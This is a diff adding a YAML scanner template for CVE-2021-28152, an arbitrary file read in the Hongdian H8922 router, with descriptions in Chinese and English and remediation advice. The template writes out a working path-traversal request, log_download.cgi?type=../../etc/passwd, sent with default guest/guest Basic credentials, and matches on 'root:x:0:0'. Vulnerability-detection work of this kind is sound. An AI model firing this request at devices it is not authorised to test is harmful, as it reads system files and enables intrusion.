@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3105
+CVEId: CVE-2021-28152
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /log_download.cgi?type=../../etc/passwd
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Authorization: Basic Z3Vlc3Q6Z3Vlc3Q=
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏电-H8922-后台任意文件读取漏洞-CVE-2021-28152
+    Description: |-
+      宏电 H8922 后台存在任意文件读取漏洞，低权限用户通过漏洞可以获取任意文件内容
+      按预期响应特征判定：响应包含特征串「root:x:0:0」即判定。 依据：原文PoC：log_download.cgi type参数路径遍历读取/etc/passwd，Basic认证用原文记载的默认低权限guest/guest；判定依据passwd文件内容root:x:0:0
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: 宏电-H8922-后台任意文件读取漏洞-CVE-2021-28152
+  en:
+    Name: H8922 Arbitrary File Read
+    Description: |-
+      Judged by expected response signature: "root:x:0:0".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: H8922
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2021-28152
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
